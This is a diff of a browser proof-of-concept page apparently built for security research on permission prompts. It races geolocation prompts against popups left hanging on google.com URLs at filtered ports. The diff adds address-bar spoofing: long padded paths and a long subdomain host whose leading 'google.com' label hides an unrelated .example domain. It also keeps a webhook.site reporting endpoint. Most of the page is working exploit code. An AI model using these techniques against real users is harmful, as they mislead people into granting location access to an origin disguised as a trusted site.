@@ -21,10 +21,10 @@ small{color:#666}
 <div id="panel">
   <p><b>Idea:</b> open a popup to a trusted-but-hanging origin (navigation stays provisional), then call the geolocation prompt — from the opener and from the popup — while the popup URL is showing the trusted target. If the prompt binds to the provisional target origin instead of the real document, that's a desync.</p>
 
-  <button onclick="t1()">T1: prompt in opener while popup hangs on google.com</button>
-  <button onclick="t2()">T2: prompt INSIDE popup (about:blank) via opener write</button>
-  <button onclick="t3()">T3: popup to google.com, prompt right after open()</button>
-  <button onclick="t4()">T4: noopener popup + opener prompt race</button>
+  <button onclick="t1()">T1: window.open LONG url (:8080) hang + opener prompt</button>
+  <button onclick="t2()">T2: about:blank popup, prompt in popup, nav LONG url</button>
+  <button onclick="t3()">T3: window.open LONG url (:81) + immediate prompt</button>
+  <button onclick="t4()">T4: window.open LONG SUBDOMAIN host + prompt race</button>
   <div class="notice">Demo only &mdash; benign, coordinates never sent.</div>
 </div>
 
@@ -35,8 +35,21 @@ const WEBHOOK = 'https://webhook.site/a132a5ec-337f-46d5-958f-f8a8f9376120';
 var L=document.getElementById('log'); function l(m){L.textContent+=m+'\n';}
 document.getElementById('org').textContent = location.origin;
 
-const HANG = 'https://google.com:4433/';          // filtered port -> hangs
-const HANG2= 'https://google.com:8443/';
+// Non-443 ports that hang (filtered -> navigation stays provisional).
+// Long URL: trusted host at the START, then a very long path/hash so the
+// address bar can only render the leftmost part = "google.com...".
+var PAD = 'a'.repeat(1800);
+var LONGHASH = '#' + 'google.com/'.repeat(120) + PAD;
+function longURL(port){
+  return 'https://google.com:'+port+'/'+ 'login/'.repeat(40) + PAD + LONGHASH;
+}
+// subdomain-style: trusted label leads, real (hanging) host is far right
+function longHost(){
+  return 'https://google.com.'+ 'secure.'.repeat(30) + 'login-verify-'+PAD.slice(0,300) +'.example:8080/';
+}
+const HANG  = longURL(8080);
+const HANG2 = longURL(81);
+const HANG3 = longURL(7000);
 
 function proof(tag,status){
   var p=new URLSearchParams({poc:'perm-desync-popup',variant:tag,status:status,
@@ -77,23 +90,26 @@ function t2(){
     w.document.close();
   }catch(e){ l('  write err '+e.message); }
   setTimeout(function(){ askGeo('T2-popup', w); }, 50);
-  setTimeout(function(){ try{ w.location.href=HANG; }catch(e){ l('  nav err '+e.message);} }, 120);
+  setTimeout(function(){ try{ w.location.href=HANG2; }catch(e){ l('  nav err '+e.message);} }, 120);
 }
 
 /* T3: open google.com popup and fire opener prompt immediately (provisional). */
 function t3(){
-  l('T3: popup google.com + immediate opener prompt');
-  var w=window.open(HANG2,'_blank');
+  l('T3: window.open LONG url :81 + immediate opener prompt');
+  var w=window.open(HANG3,'_blank');
   if(!w){ l('  popup blocked'); return; }
   askGeo('T3-opener', window);
+  [40,120,300].forEach(function(ms){ setTimeout(function(){ askGeo('T3-opener', window); }, ms); });
   setTimeout(function(){ try{w.close();}catch(e){} }, 3500);
 }
 
-/* T4: noopener popup (separate browsing context) + opener prompt race. */
+/* T4: window.open to a LONG trusted-leading SUBDOMAIN host (hangs) + race. */
 function t4(){
-  l('T4: noopener popup + opener prompt');
-  window.open(HANG,'_blank','noopener');
-  [30,100,250].forEach(function(ms){ setTimeout(function(){ askGeo('T4-opener', window); }, ms); });
+  l('T4: window.open LONG subdomain host + opener prompt race');
+  var w=window.open(longHost(),'_blank');
+  if(!w){ l('  popup blocked'); return; }
+  [30,100,250,500].forEach(function(ms){ setTimeout(function(){ askGeo('T4-opener', window); }, ms); });
+  setTimeout(function(){ try{w.close();}catch(e){} }, 4000);
 }
 </script>
 </body>
